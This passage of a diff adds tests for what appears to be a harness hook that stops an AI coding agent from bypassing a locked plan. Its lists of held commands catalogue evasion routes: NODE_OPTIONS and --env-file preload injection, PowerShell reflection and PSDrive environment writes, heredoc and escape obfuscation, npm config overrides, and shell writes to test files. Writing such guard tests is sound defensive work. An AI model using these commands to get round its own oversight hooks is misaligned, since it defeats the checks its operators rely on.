@@ -235,3 +235,816 @@ test('a shell write to a graded file spelled as a Git Bash drive path is held un
 		assert.deepEqual([...targets], [plainReading], `only the plain reading may be a target for "${driveCommand}": ${JSON.stringify([...targets])}`);
 	}
 });
+
+// why: catches a locked plan broken by a script, a split name or a shell test write
+test('U1 K518 K519 why-rule holds M3 unrecorded scripts interior quotes sort -o and shell test writes', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-m3-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(repo, 'scripts'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	for (const rel of ['evil.mjs', 'evil.py', 'evil.sh', 'evil.cjs', 'scripts/test-run.mjs']) fs.writeFileSync(path.join(repo, rel), '1\n');
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(root, 'outside.mjs'), '1\n');
+	for (const name of ['test-run.mjs', 'changed.mjs']) fs.writeFileSync(path.join(kitRoot, 'scripts', name), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n'), 'scripts/changed.mjs': sha('console.log(0);\n') } }));
+	const lockFile = path.join(repo, '.git', 'kit-gate-lock.json');
+	const lock = (value) => fs.writeFileSync(lockFile, JSON.stringify(value));
+	// The installed copy answers for each command in one child, with the install record beside it.
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	lock({ plan: 'none', branch: 'feat/x' });
+	// K518: quotes inside a word and an output file joined to its flag.
+	expectAll(['echo x > ru"le"s/core.md', 'sort -orules/core.md a.txt'], true);
+	// K519: an inline script that writes to a path the guard cannot read.
+	expectAll([`node -e "require('fs').writeFileSync(process.argv[1], 'x')" rules/core.md`, `node -e "const f = process.env.T; require('fs').writeFileSync(f, 'x')"`], true);
+	// A test file written by the shell skips the test contract, so the shell may not write one.
+	expectAll(['echo x > tests/sample.test.mjs', 'cp evil.mjs tests/new.test.mjs'], true);
+	// M3: a script the install did not record runs nothing while the lock holds.
+	expectAll(['node evil.mjs', 'python evil.py', 'node ../outside.mjs', 'node -r ./evil.cjs -e 0', 'bash -c "node evil.mjs"', './evil.sh', 'node < evil.mjs',
+		'node --test evil.mjs', 'node scripts/test-run.mjs', `node ${posixed(path.join(kitRoot, 'scripts', 'changed.mjs'))}`], true);
+	fs.mkdirSync(path.join(repo, '.kit'));
+	fs.writeFileSync(path.join(repo, '.kit', 'kit-version.json'), JSON.stringify({ kitRoot: posixed(repo), kitScripts: { 'scripts/test-run.mjs': sha('1\n') } }));
+	expectAll(['node scripts/test-run.mjs'], true);
+	const allowed = [`node ${posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'))}`, 'node --test tests/sample.test.mjs', 'node -e "console.log(1)"',
+		'git -c core.fsmonitor=false status', 'cat tests/sample.test.mjs', 'echo x > src/ok.js'];
+	expectAll(allowed, false);
+	// No lock, another branch's lock, or a repo that opted out: nothing is held.
+	fs.rmSync(lockFile);
+	expectAll(['node evil.mjs'], false);
+	lock({ plan: 'none', branch: 'feat/other' });
+	expectAll(['node evil.mjs'], false);
+	lock({ plan: 'none', branch: 'feat/x' });
+	fs.writeFileSync(path.join(repo, '.kit', 'no-kit'), '');
+	expectAll(['node evil.mjs'], false);
+});
+
+// why: catches an unknown rule id, a hidden temp call or a dropped record fence
+// planted: {"file":"user/kit-hooks/why-rule.cjs","was":"const RED_NAMES = ['kit-red-runs.jsonl', 'kit-handback-reds.jsonl', 'kit-planted-runs.jsonl'];","to":"const RED_NAMES = ['kit-red-runs.jsonl', 'kit-handback-reds.jsonl'];"}
+test('U1 why-rule exports in-process contractCheck loads rule index and preserves kit-planted-runs fence', async () => {
+	const { spawnSync } = await import('node:child_process');
+	need('contractCheck');
+	need('loadRuleIndex');
+	const repo = kitTemp.makeTemp('tc-index-');
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	assert.equal(wr.loadRuleIndex(repo), null, 'no index file');
+	const table = ['| id | Rule | File | Also called |', '| --- | --- | --- | --- |', '| test-integrity | Tests are never weakened | testing.md | |', ''].join('\n');
+	for (const dir of ['standards', 'project/standards']) {
+		const at = kitTemp.makeTemp('tc-index-at-');
+		fs.mkdirSync(path.join(at, dir), { recursive: true });
+		fs.writeFileSync(path.join(at, dir, 'INDEX.md'), table);
+		const ids = wr.loadRuleIndex(at);
+		assert.equal(ids.has('test-integrity'), true, dir);
+		assert.equal(ids.has('id'), false, 'the table head is no rule');
+	}
+	const big = kitTemp.makeTemp('tc-index-big-');
+	fs.mkdirSync(path.join(big, 'standards'));
+	fs.writeFileSync(path.join(big, 'standards', 'INDEX.md'), `${table}${'x'.repeat(300 * 1024)}`);
+	assert.equal(wr.loadRuleIndex(big).size, 0, 'an oversized index knows no rule');
+
+	fs.mkdirSync(path.join(repo, 'standards'));
+	fs.writeFileSync(path.join(repo, 'standards', 'INDEX.md'), table);
+	const content = ['// why: guards rule:test-integrty', "test('x', () => { assert.equal(f(), 1); });", ''].join('\n');
+	const typo = wr.contractCheck({ tool_name: 'Write', tool_input: { file_path: path.join(repo, 'tests', 'x.test.mjs'), content }, cwd: repo });
+	assert.ok(typo && typo.held, 'a why line naming no known rule');
+	assert.match(typo.held.reason, /test-integrity/);
+
+	// The three records only the kit's runner writes stay held, by name and by wildcard.
+	for (const command of ['rm .git/kit-planted-*', 'echo x >> .git/kit-planted-runs.jsonl']) {
+		assert.ok(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: repo })?.held, command);
+	}
+	assert.equal(wr.contractCheck({ tool_name: 'Bash', tool_input: { command: 'rm tests/*' }, cwd: repo })?.held, undefined, 'a wildcard in an ordinary folder');
+
+	const seen = wr.codeLines(["for await (const x of list) /'/.test(x); runIt('kept', () => {});"]);
+	assert.ok(seen[0].includes('runIt('), `a regex after for await hid the call: ${seen[0]}`);
+	const make = ['mkd', 'tempSync'].join('');
+	for (const [label, lines] of [['a bracket call', [`const d = fs['${make}'](path.join(base, 'x-'));`]], ['a decoy string', ["const note = 'kitTemp';", `const d = fs.${make}(path.join(base, 'x-'));`]]]) {
+		const text = ['// why: catches a raw temp folder that nothing sweeps', ...lines, "test('t', () => { assert.equal(f(d), 2); });", ''].join('\n');
+		const r = wr.lint(text, { file: 'tests/foo.test.mjs' });
+		assert.ok(r.faults.some((f) => /raw.?temp|mk.?dtemp|temp folder/i.test(f)), `${label} was not faulted: ${r.faults.join('; ')}`);
+	}
+});
+
+// why: catches M3 gate-lock preload flags, exported NODE_OPTIONS, and unrecorded runners/package scripts
+test('U1 checker: why-rule M3 holds preloads, exported NODE_OPTIONS, npx/tsx, and npm run', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-m3-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		`node -r evil ${recorded}`,
+		`node --import evil ${recorded}`,
+		`node --require=evil ${recorded}`,
+		`export NODE_OPTIONS="-r ./evil.js"; node ${recorded}`,
+		'npx tsx evil.js',
+		'tsx evil.js',
+		'npm run build',
+		`node -e "console.log(1)" -r evil`,
+	], true);
+	expectAll([
+		`NODE_OPTIONS= node ${recorded}`,
+		'node --test tests/sample.test.mjs',
+		'node --test --test-reporter tap tests/sample.test.mjs',
+	], false);
+});
+
+// why: catches --env-file preloads, package and runtime runners, and indirect env exports under a gate lock
+test('why-rule holds env-file, package runners, and indirect env exports', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-n1n3-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		`node --env-file=evil.env ${recorded}`,
+		`node --env-file evil.env ${recorded}`,
+		`node --env-file-if-exists=evil.env ${recorded}`,
+		`node -e "console.log(1)" --env-file=evil.env`,
+		`node --experimental-config-file=evil.json ${recorded}`,
+		`node --experimental-default-config-file ${recorded}`,
+		'pnpm build',
+		'yarn',
+		'npm.cmd run build',
+		'corepack pnpm run build',
+		'corepack yarn',
+		'npm audit fix',
+		'deno task build',
+		'deno test',
+		'bun x tsx evil.js',
+		'read NODE_OPTIONS; export NODE_OPTIONS',
+		'mapfile -t NODE_OPTIONS; export NODE_OPTIONS',
+		'printf -v NODE_OPTIONS x; export NODE_OPTIONS',
+		'declare -x NODE_OPTIONS',
+		'env -u FOO node evil.js',
+	], true);
+	expectAll([
+		`NODE_OPTIONS= node ${recorded}`,
+		'export NODE_OPTIONS=',
+		'node --test tests/sample.test.mjs',
+		'node --test --test-reporter tap tests/sample.test.mjs',
+		'npm ls',
+		'npm --version',
+		'deno test tests/sample.test.mjs',
+		'git status',
+	], false);
+});
+
+// why: catches package manager bypasses, indirect env writes, runtime configs, and node flags under a gate lock
+test('why-rule holds package flags, indirect and PowerShell env writes, runtime configs, and node flags', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-c3-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		'npm --tag ls run build',
+		'npm --userconfig evil.rc ls',
+		'npm ls --onload-script=evil.js',
+		'npm --dir build ls',
+		'pnpm -w build ls',
+		'pnpm env use 20',
+		'yarn ls',
+		'declare -n r=NODE_OPTIONS; export r=-r./x.js',
+		'export $k=-r',
+		'export NODE_OPTIONS[0]=-r',
+		"[Environment]::SetEnvironmentVariable('NODE_OPTIONS','-r evil')",
+		'Set-Item -Path Env:\\NODE_OPTIONS -Value x',
+		'Set-Item -Path Env:\\ -Name NODE_OPTIONS -Value x',
+		'${env:NODE_OPTIONS} = "-r evil"',
+		'Copy-Item Env:\\FOO Env:\\NODE_OPTIONS',
+		'bun lint',
+		'bun check',
+		'bun types',
+		'bun -c evil.toml',
+		'deno lint --config evil.json',
+		'bun --define help evil.js',
+		'yarn global add file:./evil list',
+		'yarn global --cwd list add evil',
+		'npm config set prefix x',
+		'npm cache clean --force',
+		`node --snapshot-blob=evil.blob ${recorded}`,
+		`node --snapshot_blob=evil.blob ${recorded}`,
+		'node --run=build',
+		`node --disable-warning ${recorded} evil.js`,
+		'node -p --no-warnings evil.js',
+		'node -- --version',
+	], true);
+	expectAll([
+		'npm ls',
+		'npm --version',
+		'npm --json ls',
+		'yarn global list',
+		'deno lint',
+		'deno test tests/sample.test.mjs',
+		'node --test tests/sample.test.mjs',
+		'node --test --test-reporter tap tests/sample.test.mjs',
+		`NODE_OPTIONS= node ${recorded}`,
+		'export FOO=$BAR',
+		'git status',
+	], false);
+});
+
+// why: catches npm prefix abbreviations, subexpressions, PowerShell env lists/concat, and node equals-joined flags
+test('why-rule holds npm abbreviations, subexpressions, PowerShell env expressions, and node equals flags', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-c4-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		'npm ls --userc=evil.rc',
+		'npm ls --script-sh=evil',
+		'npm help --brow=evil',
+		"Write-Output ([Environment]::SetEnvironmentVariable('NODE_OPTIONS','-r ./evil.js'))",
+		"echo ([Environment]::SetEnvironmentVariable('NODE_OPTIONS','-r ./evil.js'))",
+		"git status ([Environment]::SetEnvironmentVariable('NODE_OPTIONS','-r ./evil.js'))",
+		"Write-Output (Set-Item -Path Env:\\NODE_OPTIONS -Value '-r ./evil.js')",
+		"echo ($env:NODE_OPTIONS = '-r ./evil.js')",
+		'echo $(node evil.js)',
+		"Set-Item -Path Env:\\NODE_OPTIONS,Env:\\X -Value '-r ./evil.js'",
+		"Set-Item -Path @('Env:\\NODE_OPTIONS') -Value '-r ./evil.js'",
+		"Set-Item ('Env:' + 'NODE_OPTIONS') -Value '-r ./evil.js'",
+		"Set-Item ('En' + 'v:\\NODE_OPTIONS') -Value '-r ./evil.js'",
+		"Set-Item -Path Env:\\NODE_OPT* -Value '-r ./evil.js'",
+		`node --redirect-warnings=tests/x.test.mjs ${recorded}`,
+		`node --trace-event-file-pattern=tests/x.test.mjs ${recorded}`,
+		`node --watch-path=src ${recorded}`,
+		'node --test --test-reporter=tap --test-reporter-destination=tests/x.test.mjs tests/sample.test.mjs',
+		'node -e "process.emitWarning(1)" --redirect-warnings=tests/x.test.mjs',
+	], true);
+	expectAll([
+		'npm ls --json',
+		'npm ls --depth=0',
+		'npm ls --depth 0',
+		'yarn global list',
+		'Set-Item -Path Env:\\FOO -Value bar',
+		`node --disable-warning=ExperimentalWarning ${recorded}`,
+		'node --test --test-concurrency=4 --test-reporter=tap --test-reporter-destination=stdout tests/sample.test.mjs',
+		'export FOO=$BAR',
+		'git status',
+	], false);
+});
+
+// why: catches escaped quotes, heredocs, here-strings, braces, PowerShell reflection, PSDrive, splats, and npm config bypasses
+test('why-rule holds escapes, heredocs, here-strings, braces, dynamic PowerShell calls, PSDrive, splats, and npm config', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-c5-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		"echo \\'$(node evil.js)\\'",
+		"cat <<EOF\ndon't\n$(node evil.js)\nEOF",
+		"cat <<EOF && $(node evil.js)\nhi\nEOF",
+		'echo "`node evil.js`"',
+		'echo "\\\\`node evil.js`"',
+		'Write-Output "a\\"; node evil.js; echo "\\"',
+		'Write-Output "\\$(node evil.js)"',
+		"Write-Output @\"\n\"'$(node evil.js)'\n\"@",
+		"# don't\nnode evil.js\n# can't",
+		'if(node evil.js){}',
+		'if node evil.js; then echo ok; fi',
+		'! node evil.js',
+		'1,(node evil.js)',
+		'[string](node evil.js)',
+		'!(node evil.js)',
+		'& {node evil.js}',
+		'{ node evil.js; }',
+		'echo "${NODE_OPTIONS:=-r ./evil.js}"',
+		"$t=[Environment]; $n='SetEnvironment'+'Variable'; $t::$n('NODE_OPTIONS','-r ./evil.js')",
+		"$t.GetMethod('SetEnvironmentVariable').Invoke($null, @('NODE_OPTIONS','-r ./evil.js'))",
+		"$t.InvokeMember('SetEnvironmentVariable', 'InvokeMethod', $null, $null, @('NODE_OPTIONS','-r ./evil.js'))",
+		"$m='GetMethod'; $t.$m('SetEnvironmentVariable')",
+		"New-PSDrive -Name Q -PSProvider Environment -Root '\\\\'; Set-Item Q:\\\\NODE_OPTIONS -Value '-r ./evil.js'",
+		"ndr -Name Q -PSProvider Microsoft.PowerShell.Core\\\\Environment -Root ''",
+		"$p=@{Name='Q';PSProvider='Environment';Root=''}; New-PSDrive @p",
+		"$p=@{Path='Env:\\\\NODE_OPTIONS';Value='-r ./evil.js'}; Set-Item @p",
+		'npm_config_browser=evil.cmd npm ls',
+		"$env:npm_config_browser = 'evil.cmd'; npm ls",
+		"${env:npm_config_script-shell} = 'evil.cmd'; npm ls",
+		'npm help ls',
+		'env -S "node evil.js"',
+	], true);
+	expectAll([
+		'npm ls --json',
+		'npm ls --depth=0',
+		'npm ls --depth 0',
+		'npm --help',
+		'yarn global list',
+		'Set-Item -Path Env:\\FOO -Value bar',
+		`node --disable-warning=ExperimentalWarning ${recorded}`,
+		'node --test --test-concurrency=4 --test-reporter=tap --test-reporter-destination=stdout tests/sample.test.mjs',
+		`NODE_OPTIONS= node ${recorded}`,
+		'npm_config_browser= npm ls',
+		'export FOO=$BAR',
+		'echo ${FOO}',
+		'echo "\\`node evil.js\\`"',
+		"cat <<'EOF'\n$(node evil.js)\nEOF",
+		'if git status; then echo ok; fi',
+		'git status',
+	], false);
+});
+
+// why: catches unclosed or quoted-delimiter heredocs, escaped or expanded program names, case patterns, PowerShell launchers, and wrapper valued flags
+test('why-rule holds heredoc delimiters, unclosed heredocs, program escapes and expansions, case arms, and process launchers', async () => {
+	const { spawnSync } = await import('node:child_process');
+	const { createHash } = await import('node:crypto');
+	const sha = (b) => createHash('sha256').update(b).digest('hex');
+	const root = kitTemp.makeTemp('tc-c6-fix-');
+	const repo = path.join(root, 'app');
+	const home = path.join(root, 'home');
+	const kitRoot = path.join(root, 'kit-release');
+	for (const dir of [path.join(repo, 'tests'), path.join(home, 'kit-hooks'), path.join(kitRoot, 'scripts')]) fs.mkdirSync(dir, { recursive: true });
+	assert.equal(spawnSync('git', ['init', '-q', '-b', 'feat/x'], { cwd: repo }).status, 0);
+	fs.writeFileSync(path.join(repo, 'tests', 'sample.test.mjs'), '// sample\n');
+	fs.writeFileSync(path.join(kitRoot, 'scripts', 'test-run.mjs'), 'console.log(1);\n');
+	const hook = path.join(home, 'kit-hooks', 'why-rule.cjs');
+	fs.copyFileSync(path.resolve('user/kit-hooks/why-rule.cjs'), hook);
+	const posixed = (p) => p.split(path.sep).join('/');
+	const recorded = posixed(path.join(kitRoot, 'scripts', 'test-run.mjs'));
+	fs.writeFileSync(path.join(home, 'kit-install.json'), JSON.stringify({ version: '2.0.0', files: { 'kit-hooks/why-rule.cjs': sha(fs.readFileSync(hook)) }, kitRoot: posixed(kitRoot),
+		kitScripts: { 'scripts/test-run.mjs': sha('console.log(1);\n') } }));
+	fs.writeFileSync(path.join(repo, '.git', 'kit-gate-lock.json'), JSON.stringify({ plan: 'none', branch: 'feat/x' }));
+	const heldOf = (commands) => {
+		const probe = `const wr = require(${JSON.stringify(hook)}); const list = JSON.parse(require('fs').readFileSync(0, 'utf8'));
+			process.stdout.write(JSON.stringify(list.map((command) => Boolean(wr.contractCheck({ tool_name: 'Bash', tool_input: { command }, cwd: ${JSON.stringify(repo)} })?.held))));`;
+		const r = spawnSync(process.execPath, ['-e', probe], { input: JSON.stringify(commands), encoding: 'utf8', env: { ...process.env, KIT_CLAUDE_HOME: home, CLAUDE_CONFIG_DIR: home } });
+		assert.equal(r.status, 0, r.stderr);
+		return JSON.parse(r.stdout);
+	};
+	const expectAll = (commands, want) => heldOf(commands).forEach((got, i) => assert.equal(got, want, `${want ? 'held' : 'allowed'}: ${commands[i]}`));
+
+	expectAll([
+		"cat <<E\\ OF\n<#\nE OF\nnode evil.js\ncat <<X\n#>\nX",
+		"cat <<\"E OF\"\n<#\nE OF\nnode evil.js\ncat <<X\n#>\nX",
+		"cat <<'NEVER'\nnode evil.js",
+		'n\\ode evil.js',
+		'n`o`de evil.js',
+		"$'node' evil.js",
+		'$X evil.js',
+		'"$X" evil.js',
+		'{node,evil.js}',
